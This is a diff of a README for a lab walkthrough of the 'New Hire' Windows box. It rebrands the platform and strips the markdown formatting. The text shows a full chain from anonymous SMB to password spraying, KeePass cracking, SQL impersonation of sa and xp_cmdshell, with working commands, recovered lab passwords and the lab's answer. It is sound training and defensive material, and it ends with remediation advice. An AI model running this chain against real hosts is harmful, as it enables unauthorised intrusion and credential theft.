@@ -1,30 +1,25 @@
 <div align="center">
-  <img src="images/banner.png" alt="New Hire — HTB / OSCP-LK walkthrough by Sharat S Unnithan" width="100%">
+  <img src="images/banner.png" alt="New Hire — Hack Smarter Labs walkthrough by Sharat S Unnithan" width="100%">
 </div>
 
-<h1 align="center">New Hire — HTB / OSCP-LK Walkthrough</h1>
+<h1 align="center">New Hire — Hack Smarter Labs Walkthrough</h1>
 
 <p align="center">
-  <img src="https://img.shields.io/badge/Platform-Hack%20The%20Box-9FEF00?style=for-the-badge&logo=hackthebox&logoColor=black" alt="Hack The Box">
+  <img src="https://img.shields.io/badge/Platform-Hack%20Smarter%20Labs-FF6B6B?style=for-the-badge&logo=hackthebox&logoColor=black" alt="Hack Smarter Labs">
   <img src="https://img.shields.io/badge/OS-Windows%20Server%202022-0078D6?style=for-the-badge&logo=windows&logoColor=white" alt="Windows Server 2022">
   <img src="https://img.shields.io/badge/Category-Windows%20%2F%20MSSQL-4B5563?style=for-the-badge" alt="Windows / MSSQL">
   <img src="https://img.shields.io/badge/Status-Solved-3FB950?style=for-the-badge" alt="Solved">
 </p>
 
 <p align="center">
-  <b>Designed &amp; documented by <a href="https://github.com/SHARAT-S-UNNITHAN/New-Hire-HTB.git">Sharat S Unnithan</a></b><br>
-  <a href="https://medium.com/@sharatsunnithan3/htb-oscp-lk-new-hire-from-anonymous-smb-to-sql-server-impersonation-4f492aa22f2b">
+  <b>Designed &amp; documented by <a href="https://github.com/SHARAT-S-UNNITHAN/New-Hire-HTB">Sharat S Unnithan</a></b><br>
+  <a href="https://medium.com/@sharatsunnithan3/htb-oscp-lk-new-hire-from-anonymous-smb-to-sql-server-impersonation-4f492aa22f2b?sharedUserId=sharatsunnithan3">
     <img src="https://img.shields.io/badge/Medium-Read%20the%20article-000000?style=flat-square&logo=medium&logoColor=white" alt="Medium article">
   </a>
-  <a href="https://github.com/SHARAT-S-UNNITHAN/New-Hire-HTB.git/new-hire-walkthrough">
+  <a href="https://github.com/SHARAT-S-UNNITHAN/New-Hire-HTB">
     <img src="https://img.shields.io/badge/GitHub-View%20repository-181717?style=flat-square&logo=github&logoColor=white" alt="GitHub repository">
   </a>
 </p>
-
-> [!NOTE]
-> **Placeholders to replace before publishing:** `your-username`, `your-handle`, and the
-> Medium article ID `000000000000` in the links above. Search for `PLACEHOLDER` in this file.
-> The repository name used here is `new-hire-walkthrough`.
 
 > [!WARNING]
 > This write-up contains lab credentials and the final answer. Keep the repository
@@ -148,89 +143,65 @@ flowchart LR
     style H fill:#1f2937,stroke:#ffa657,color:#f0f6fc
     style J fill:#1f2937,stroke:#3fb950,color:#f0f6fc
     style K fill:#0d2818,stroke:#3fb950,color:#7ee787
-```
 
-**Short version:** HR share leak → password spray → IT share → KeePass → Fred's WinRM →
-SQL `IMPERSONATE sa` → `xp_cmdshell` → read `sysadmin`'s `ssh.lnk` → validate.
-
----
-
-## Walkthrough
-
-### 1. Reconnaissance
+Short version: HR share leak → password spray → IT share → KeePass → Fred's WinRM →
+SQL IMPERSONATE sa → xp_cmdshell → read sysadmin's ssh.lnk → validate.
+Walkthrough
+1. Reconnaissance
 
 The external scan shows a Windows-only surface: RPC, SMB, RDP and WinRM. There is no web
 application, no FTP, no SSH and no externally reachable MSSQL.
+<p align="center"> <img src="images/01-recon.png" alt="Nmap scan of 10.1.34.97" width="900"> </p><p align="center"><i>Nmap: 135, 139, 445, 3389 and 5985 open; 1433 filtered from the outside.</i></p>
 
-<p align="center">
-  <img src="images/01-recon.png" alt="Nmap scan of 10.1.34.97" width="900">
-</p>
-
-<p align="center"><i>Nmap: 135, 139, 445, 3389 and 5985 open; 1433 filtered from the outside.</i></p>
-
-The filtered `1433` matters later. A service bound to `127.0.0.1` is invisible to an
+The filtered 1433 matters later. A service bound to 127.0.0.1 is invisible to an
 external scan but fully reachable from a shell on the host.
+bash
 
-```bash
 nmap -Pn -p- -T4 --min-rate 2000 --open 10.1.34.97
 nmap -Pn -sV -sC -p135,139,445,3389,5985 10.1.34.97
-```
 
-**Takeaway:** on a workgroup Windows host, credentials and shares are the attack surface.
+Takeaway: on a workgroup Windows host, credentials and shares are the attack surface.
+2. The HR share leak
 
----
+Anonymous SMB listing exposes two custom shares: HR and IT. HR is world-readable;
+IT is not.
+bash
 
-### 2. The HR share leak
-
-Anonymous SMB listing exposes two custom shares: `HR` and `IT`. `HR` is world-readable;
-`IT` is not.
-
-```bash
 smbclient -L //10.1.34.97 -N
 smbclient "//10.1.34.97/HR" -N -c "recurse ON; ls"
-```
 
-Inside `employees.eml` is a shared temporary password:
+Inside employees.eml is a shared temporary password:
+<p align="center"> <img src="images/02-hr-email.png" alt="employees.eml leaking MegaCorp2026!" width="800"> </p><p align="center"><i>The HR share leaks the onboarding password in plain text.</i></p>
 
-<p align="center">
-  <img src="images/02-hr-email.png" alt="employees.eml leaking MegaCorp2026!" width="800">
-</p>
+New_Employees.pdf supplies the names: Alvin Glein, Jen Daya, Tim Torner, Jose Castillo
+and Lynda Smith. The username convention is first.last.
 
-<p align="center"><i>The HR share leaks the onboarding password in plain text.</i></p>
-
-`New_Employees.pdf` supplies the names: Alvin Glein, Jen Daya, Tim Torner, Jose Castillo
-and Lynda Smith. The username convention is `first.last`.
-
-**Finding:** `MegaCorp2026!` is the shared temporary password for new hires.
-
----
-
-### 3. Spray, foothold and the IT share
+Finding: MegaCorp2026! is the shared temporary password for new hires.
+3. Spray, foothold and the IT share
 
 One password, a handful of usernames, one attempt each:
+bash
 
-```bash
 nxc smb 10.1.34.97 -u users.txt -p 'MegaCorp2026!' --continue-on-success
-```
 
-```text
+text
+
 [+] WIN-0MTGMLVOBBO\alvin.glein:MegaCorp2026! (Guest)
 [+] WIN-0MTGMLVOBBO\jen.daya:MegaCorp2026! (Guest)
 [+] WIN-0MTGMLVOBBO\tim.torner:MegaCorp2026!
 [+] WIN-0MTGMLVOBBO\jose.castillo:MegaCorp2026!
 [+] WIN-0MTGMLVOBBO\lynda.smith:MegaCorp2026! (Guest)
-```
 
-The `(Guest)` tag matters. It means netexec fell back to a guest session: those are not
-real authenticated accounts. Only `tim.torner` and `jose.castillo` are genuine hits.
+The (Guest) tag matters. It means netexec fell back to a guest session: those are not
+real authenticated accounts. Only tim.torner and jose.castillo are genuine hits.
 
-With `tim.torner`, the IT share opens:
+With tim.torner, the IT share opens:
+bash
 
-```bash
 smbclient "//10.1.34.97/IT" -U 'tim.torner%MegaCorp2026!' -c "recurse ON; ls"
-```
 
-```text
+text
+
 cisco_b_install-guide.pdf
 Database.kdb            <-- KeePass vault
 Exchange_migration.pdf
@@ -238,260 +209,203 @@ PsExec64.exe
 putty.exe
 readerdc_es_xa_crd_install.exe
 Service proposal.pdf
-```
 
-**Finding:** `Database.kdb` is a KeePass 1.x database sitting on a readable share.
+Finding: Database.kdb is a KeePass 1.x database sitting on a readable share.
+4. Cracking KeePass
 
----
+The .kdb format needs keepass2john + John (not pykeepass):
+bash
 
-### 4. Cracking KeePass
-
-The `.kdb` format needs `keepass2john` + John (not `pykeepass`):
-
-```bash
 keepass2john Database.kdb > kdb.hash
 john --format=KeePass --wordlist=/usr/share/wordlists/rockyou.txt kdb.hash
-```
 
-The master password is `princess` — near the top of rockyou, so it cracks instantly.
+The master password is princess — near the top of rockyou, so it cracks instantly.
+<p align="center"> <img src="images/03-keepass.png" alt="Cracked KeePass database and recovered entries" width="800"> </p><p align="center"><i>The vault yields Fred's password plus two guest-mapped decoys.</i></p>
+text
 
-<p align="center">
-  <img src="images/03-keepass.png" alt="Cracked KeePass database and recovered entries" width="800">
-</p>
-
-<p align="center"><i>The vault yields Fred's password plus two guest-mapped decoys.</i></p>
-
-```text
 Fred Green    : 7ERRI9Q0YEfvJYF
 testaccount   : noodlebooger90000     (decoy)
 legacyadmin   : hrCrazh5zKagLPQiD6wM  (decoy)
-```
 
-**Finding:** `fred.green:7ERRI9Q0YEfvJYF` is the first real credential.
+Finding: fred.green:7ERRI9Q0YEfvJYF is the first real credential.
+5. WinRM as Fred
 
----
-
-### 5. WinRM as Fred
-
-`fred.green` authenticates over WinRM and can read `HR` and read/write `IT`. He is not a
+fred.green authenticates over WinRM and can read HR and read/write IT. He is not a
 local administrator, but WinRM gives a shell on the host.
+bash
 
-```bash
 nxc winrm 10.1.34.97 -u fred.green -p '7ERRI9Q0YEfvJYF' -x 'whoami; net user'
-```
 
-```text
+text
+
 WIN-0MTGMLVOBBO\fred.green
 User accounts for \\WIN-0MTGMLVOBBO
 Administrator  DefaultAccount  fred.green
 Guest          jose.castillo   sysadmin
 tim.torner     WDAGUtilityAccount
-```
 
-That account list is the first clear sign that `sysadmin` is a separate local user.
+That account list is the first clear sign that sysadmin is a separate local user.
 
-**Foothold achieved:** interactive command execution as `fred.green` over WinRM.
-
----
-
-### 6. Finding the loopback SQL Server
+Foothold achieved: interactive command execution as fred.green over WinRM.
+6. Finding the loopback SQL Server
 
 Fred cannot query the Service Control Manager, but he can read service registry keys.
-That reveals `MSSQL$SQLEXPRESS` running as `.\sysadmin`, with the listener bound to
-`127.0.0.1:1433`.
+That reveals MSSQL$SQLEXPRESS running as .\sysadmin, with the listener bound to
+127.0.0.1:1433.
+bash
 
-```bash
 nxc winrm 10.1.34.97 -u fred.green -p '7ERRI9Q0YEfvJYF' \
   -x 'netstat -ano | findstr 1433'
-```
 
 Because WinRM already gives local execution, no tunnel is needed:
+bash
 
-```bash
 sqlcmd -S 127.0.0.1 -E -C -Q "select suser_sname(), is_srvrolemember('sysadmin')"
-```
 
-```text
+text
+
 WIN-0MTGMLVOBBO\fred.green   0
-```
 
-Fred is a normal SQL login. The next question is what he is allowed to **impersonate**.
-
----
-
-### 7. SQL Server login impersonation
+Fred is a normal SQL login. The next question is what he is allowed to impersonate.
+7. SQL Server login impersonation
 
 SQL Server supports delegation through:
+sql
 
-```sql
 GRANT IMPERSONATE ON LOGIN::<login> TO <login>
-```
 
-A login with that grant can run `EXECUTE AS LOGIN = '<login>'` and act with the target
-login's privileges without knowing its password. On this box, Fred has it on `sa`.
+A login with that grant can run EXECUTE AS LOGIN = '<login>' and act with the target
+login's privileges without knowing its password. On this box, Fred has it on sa.
+<p align="center"> <img src="images/04-sql-impersonate.png" alt="SQL Server IMPERSONATE grant on sa and xp_cmdshell whoami" width="950"> </p><p align="center"><i>Fred can become sa, and sa can turn SQL admin into OS command execution.</i></p>
+sql
 
-<p align="center">
-  <img src="images/04-sql-impersonate.png" alt="SQL Server IMPERSONATE grant on sa and xp_cmdshell whoami" width="950">
-</p>
-
-<p align="center"><i>Fred can become sa, and sa can turn SQL admin into OS command execution.</i></p>
-
-```sql
 SELECT pr.name AS grantee, p.permission_name, p.state_desc, e.name AS target
 FROM sys.server_permissions p
 JOIN sys.server_principals pr ON p.grantee_principal_id = pr.principal_id
 LEFT JOIN sys.server_principals e ON p.major_id = e.principal_id
 WHERE p.permission_name = 'IMPERSONATE';
-```
 
-```text
+text
+
 grantee                      permission_name  state_desc  target
 ---------------------------  ---------------  ----------  ------
 WIN-0MTGMLVOBBO\fred.green   IMPERSONATE      GRANT       sa
-```
 
-```sql
+sql
+
 EXECUTE AS LOGIN = 'sa';
 SELECT SUSER_SNAME() AS now_user, IS_SRVROLEMEMBER('sysadmin') AS is_sa;
-```
 
-```text
+text
+
 now_user  is_sa
 --------  -----
 sa        1
-```
 
-**Finding:** a normal SQL login can become the SQL Server system administrator.
+Finding: a normal SQL login can become the SQL Server system administrator.
+8. xp_cmdshell → code execution as sysadmin
 
----
+sa can re-enable xp_cmdshell, which runs OS commands as the SQL service account:
+sql
 
-### 8. `xp_cmdshell` → code execution as sysadmin
-
-`sa` can re-enable `xp_cmdshell`, which runs OS commands as the SQL service account:
-
-```sql
 EXEC sp_configure 'show advanced options', 1; RECONFIGURE;
 EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;
 EXEC xp_cmdshell 'whoami';
-```
 
-```text
+text
+
 output
 ------------------------
 win-0mtgmlvobbo\sysadmin
-```
 
-**Finding:** database impersonation is now OS command execution as `.\sysadmin` — the
+Finding: database impersonation is now OS command execution as .\sysadmin — the
 exact account whose password the room asks for.
+9. Reading sysadmin's ssh.lnk
 
----
+xp_cmdshell runs as sysadmin, so it can read the profile that Fred cannot:
+sql
 
-### 9. Reading sysadmin's `ssh.lnk`
-
-`xp_cmdshell` runs as `sysadmin`, so it can read the profile that Fred cannot:
-
-```sql
 EXEC xp_cmdshell 'cmd /c dir "C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents" /a';
-```
 
-Among the files is `ssh.lnk` (1,500 bytes). Rather than cat binary data through SQL
+Among the files is ssh.lnk (1,500 bytes). Rather than cat binary data through SQL
 output, encode it to base64 on the target and decode it locally:
+sql
 
-```sql
 EXEC xp_cmdshell 'powershell -c "[Convert]::ToBase64String([IO.File]::ReadAllBytes(''C:\Users\sysadmin.WIN-0MTGMLVOBBO\Documents\ssh.lnk''))"';
-```
 
-```bash
+bash
+
 strings -e l -n 4 ssh.lnk
-```
 
-<p align="center">
-  <img src="images/05-ssh-lnk.png" alt="strings output from ssh.lnk showing the password" width="950">
-</p>
+<p align="center"> <img src="images/05-ssh-lnk.png" alt="strings output from ssh.lnk showing the password" width="950"> </p><p align="center"><i>The shortcut arguments contain the ssh password in UTF-16LE.</i></p>
+text
 
-<p align="center"><i>The shortcut arguments contain the ssh password in UTF-16LE.</i></p>
-
-```text
 C:\Windows\System32\OpenSSH#admin@10.0.0.1 -p RRxcgEJSpZPnQAR90
-```
 
-**Finding:** the shortcut's `-p` argument is the sysadmin password,
-`RRxcgEJSpZPnQAR90`.
-
----
-
-### 10. Validating the password
+Finding: the shortcut's -p argument is the sysadmin password,
+RRxcgEJSpZPnQAR90.
+10. Validating the password
 
 A password is only the answer once a real service accepts it:
+<p align="center"> <img src="images/06-sysadmin-valid.png" alt="SMB and WinRM validation of sysadmin password" width="850"> </p><p align="center"><i>Live validation over SMB and WinRM. Administrator reuses the same password.</i></p>
+bash
 
-<p align="center">
-  <img src="images/06-sysadmin-valid.png" alt="SMB and WinRM validation of sysadmin password" width="850">
-</p>
-
-<p align="center"><i>Live validation over SMB and WinRM. Administrator reuses the same password.</i></p>
-
-```bash
 nxc smb   10.1.34.97 -u sysadmin      -p 'RRxcgEJSpZPnQAR90'
 nxc winrm 10.1.34.97 -u sysadmin      -p 'RRxcgEJSpZPnQAR90'
 nxc smb   10.1.34.97 -u Administrator -p 'RRxcgEJSpZPnQAR90'
-```
 
-```text
+text
+
 [+] WIN-0MTGMLVOBBO\sysadmin:RRxcgEJSpZPnQAR90
 [+] WIN-0MTGMLVOBBO\sysadmin:RRxcgEJSpZPnQAR90 (Pwn3d!)
 [+] WIN-0MTGMLVOBBO\Administrator:RRxcgEJSpZPnQAR90 (Pwn3d!)
-```
 
-**Answer:** `RRxcgEJSpZPnQAR90`
+Answer: RRxcgEJSpZPnQAR90
+Credentials recovered
+Account	Password	Notes
+fred.green	7ERRI9Q0YEfvJYF	WinRM foothold; account comment says SysAdmin (decoy)
+tim.torner	MegaCorp2026!	Real new-hire account; reads IT share
+jose.castillo	MegaCorp2026!	Real new-hire account
+testaccount	noodlebooger90000	Guest-mapped decoy
+legacyadmin	hrCrazh5zKagLPQiD6wM	Guest-mapped decoy
+sysadmin	RRxcgEJSpZPnQAR90	Asked answer; validates over SMB + WinRM
+Administrator	RRxcgEJSpZPnQAR90	Password reuse
 
----
+KeePass master password: princess
+Why this chain works
 
-## Credentials recovered
+    Anonymous HR share exposes onboarding material.
 
-| Account | Password | Notes |
-|---|---|---|
-| `fred.green` | `7ERRI9Q0YEfvJYF` | WinRM foothold; account comment says `SysAdmin` (decoy) |
-| `tim.torner` | `MegaCorp2026!` | Real new-hire account; reads IT share |
-| `jose.castillo` | `MegaCorp2026!` | Real new-hire account |
-| `testaccount` | `noodlebooger90000` | Guest-mapped decoy |
-| `legacyadmin` | `hrCrazh5zKagLPQiD6wM` | Guest-mapped decoy |
-| **`sysadmin`** | **`RRxcgEJSpZPnQAR90`** | **Asked answer; validates over SMB + WinRM** |
-| `Administrator` | `RRxcgEJSpZPnQAR90` | Password reuse |
+    Shared temporary password is stored in plain text in an email.
 
-KeePass master password: `princess`
+    Predictable usernames (first.last) make the spray trivial.
 
----
+    KeePass vault on a readable share with a rockyou-grade master password.
 
-## Why this chain works
+    Credential placement: Fred's password unlocks WinRM.
 
-1. **Anonymous HR share** exposes onboarding material.
-2. **Shared temporary password** is stored in plain text in an email.
-3. **Predictable usernames** (`first.last`) make the spray trivial.
-4. **KeePass vault on a readable share** with a rockyou-grade master password.
-5. **Credential placement**: Fred's password unlocks WinRM.
-6. **SQL `IMPERSONATE` on `sa`** lets a low-privileged login become sysadmin.
-7. **`xp_cmdshell` re-enabled** turns SQL admin into OS command execution.
-8. **Plaintext password in a `.lnk` argument** inside the service account profile.
-9. **Password reuse** between `sysadmin` and `Administrator`.
+    SQL IMPERSONATE on sa lets a low-privileged login become sysadmin.
 
----
+    xp_cmdshell re-enabled turns SQL admin into OS command execution.
 
-## Defensive lessons
+    Plaintext password in a .lnk argument inside the service account profile.
 
-| Weakness | Remediation |
-|---|---|
-| Anonymous read on HR | Require authentication and least-privilege share ACLs |
-| Plaintext temp password in email | Use a managed onboarding flow with one-time, forced-rotation secrets |
-| Weak KeePass master password | Enforce a strong master passphrase and MFA on the vault |
-| `IMPERSONATE` on `sa` | Audit `sys.server_permissions`; remove unnecessary impersonation grants |
-| `xp_cmdshell` re-enabled by `sa` | Keep it disabled; alert on `sp_configure` changes |
-| Password in `.lnk` arguments | Never store secrets in shortcut arguments; use SSH keys or a credential manager |
-| Password reuse | Unique local admin passwords (LAPS) and no cross-account reuse |
-| Loopback-only service assumed safe | Treat local services as part of the attack surface; monitor SQL logins |
+    Password reuse between sysadmin and Administrator.
+
+Defensive lessons
+Weakness	Remediation
+Anonymous read on HR	Require authentication and least-privilege share ACLs
+Plaintext temp password in email	Use a managed onboarding flow with one-time, forced-rotation secrets
+Weak KeePass master password	Enforce a strong master passphrase and MFA on the vault
+IMPERSONATE on sa	Audit sys.server_permissions; remove unnecessary impersonation grants
+xp_cmdshell re-enabled by sa	Keep it disabled; alert on sp_configure changes
+Password in .lnk arguments	Never store secrets in shortcut arguments; use SSH keys or a credential manager
+Password reuse	Unique local admin passwords (LAPS) and no cross-account reuse
+Loopback-only service assumed safe	Treat local services as part of the attack surface; monitor SQL logins
 
 Useful audit queries:
+sql
 
-```sql
 -- Who can impersonate whom?
 SELECT pr.name AS grantee, e.name AS target, p.state_desc
 FROM sys.server_permissions p
@@ -501,13 +415,10 @@ WHERE p.permission_name = 'IMPERSONATE';
 
 -- Is xp_cmdshell on?
 SELECT name, value_in_use FROM sys.configurations WHERE name = 'xp_cmdshell';
-```
 
----
+Repository contents
+text
 
-## Repository contents
-
-```text
 New_Hire/
 ├── README.md                  ← this page
 ├── Guide.md                   teaching guide (step-by-step, beginner friendly)
@@ -531,17 +442,13 @@ New_Hire/
     ├── imp.sql
     ├── runlnk2.sql
     └── ...
-```
 
-The screenshots in `images/` are rendered from the command output captured during the
-live session (and saved in `evidence/` where available), so they show the real values
+The screenshots in images/ are rendered from the command output captured during the
+live session (and saved in evidence/ where available), so they show the real values
 from the target rather than mock data.
+Quick reproduction
+bash
 
----
-
-## Quick reproduction
-
-```bash
 # 1. Scan
 nmap -Pn -p- -T4 --min-rate 2000 --open 10.1.34.97
 nmap -Pn -sV -sC -p135,139,445,3389,5985 10.1.34.97
@@ -576,41 +483,20 @@ strings -e l ssh.lnk | grep -- '-p'
 # 9. Validate
 nxc smb   10.1.34.97 -u sysadmin -p 'RRxcgEJSpZPnQAR90'
 nxc winrm 10.1.34.97 -u sysadmin -p 'RRxcgEJSpZPnQAR90'
-```
 
----
+Credits
+<p align="center"> <b>Designed &amp; documented by Sharat S Unnithan</b><br> Walkthrough, screenshots, diagrams and layout. </p><p align="center"> <a href="https://github.com/SHARAT-S-UNNITHAN/New-Hire-HTB">GitHub</a> · <a href="https://medium.com/@sharatsunnithan3/htb-oscp-lk-new-hire-from-anonymous-smb-to-sql-server-impersonation-4f492aa22f2b?sharedUserId=sharatsunnithan3">Medium</a> · Repository: <code>https://github.com/SHARAT-S-UNNITHAN/New-Hire-HTB</code> </p>
 
-## Credits
+    Suggested repo description:
+    “New Hire (Hack Smarter Labs) — Windows credential chain, MSSQL IMPERSONATE, xp_cmdshell and sysadmin password extraction.”
 
-<p align="center">
-  <b>Designed &amp; documented by Sharat S Unnithan</b><br>
-  Walkthrough, screenshots, diagrams and layout.
-</p>
+    Suggested topics: hack-smarter-labs, windows, mssql, impersonation, xp-cmdshell,
+    penetration-testing, walkthrough, keepass, smb.
 
-<p align="center">
-  <a href="https://github.com/SHARAT-S-UNNITHAN/New-Hire-HTB.git">GitHub</a> ·
-  <a href="https://medium.com/@sharatsunnithan3/htb-oscp-lk-new-hire-from-anonymous-smb-to-sql-server-impersonation-4f492aa22f2b">Medium</a> ·
-  Repository: <code>https://github.com/SHARAT-S-UNNITHAN/New-Hire-HTB.git</code>
-</p>
+Disclaimer
 
-> Replace the placeholder profile and article URLs with your own before publishing.
-> Suggested repo description:
-> **“New Hire (HTB / OSCP-LK) — Windows credential chain, MSSQL IMPERSONATE, xp_cmdshell and sysadmin password extraction.”**
->
-> Suggested topics: `htb`, `oscp`, `windows`, `mssql`, `impersonation`, `xp-cmdshell`,
-> `penetration-testing`, `walkthrough`, `keepass`, `smb`.
-
----
-
-## Disclaimer
-
-This content is for **education and authorized security testing only**. The target was a
+This content is for education and authorized security testing only. The target was a
 deliberately vulnerable lab environment. Do not use these techniques against systems you
 do not own or have explicit written permission to test. The author is not responsible for
 misuse.
-
----
-
-<p align="center">
-  <sub>Made with care by <b>Sharat S Unnithan</b> · New Hire · HTB / OSCP-LK</sub>
-</p>
+<p align="center"> <sub>Made with care by <b>Sharat S Unnithan</b> · New Hire · Hack Smarter Labs</sub> </p> ```
